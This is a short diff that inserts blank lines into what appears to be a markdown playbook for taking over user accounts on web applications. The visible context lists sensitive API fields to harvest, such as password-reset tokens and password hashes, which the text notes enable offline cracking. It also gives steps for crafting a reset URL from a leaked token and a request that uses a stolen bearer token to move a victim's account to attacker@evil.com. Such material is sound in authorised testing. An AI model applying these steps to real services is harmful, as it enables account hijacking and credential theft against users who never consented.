@@ -35,6 +35,7 @@ Response includes sensitive fields not displayed in UI:
 ```
 
 Fields to look for:
+
 - `emailVerificationToken` / `email_verification_token`
 - `passwordResetToken` / `reset_token` / `resetPasswordToken`
 - `password` (bcrypt/argon2 hash — enables offline cracking)
@@ -73,6 +74,7 @@ Team invitations require no confirmation. Once target added to attacker's team, 
   }
 }
 ```
+
 **Step 5:** Craft reset URL: `https://app.target.example.com/verify/<passwordResetToken>`
 **Step 6:** Set new password, authenticate as victim.
 
@@ -109,6 +111,7 @@ Authorization: Bearer STOLEN_TOKEN
 {"email": "attacker@evil.com", "password": "newpassword"}
 ```
 ---
+
 ## Reconnaissance Checklist
 ```bash
 GET /api/user
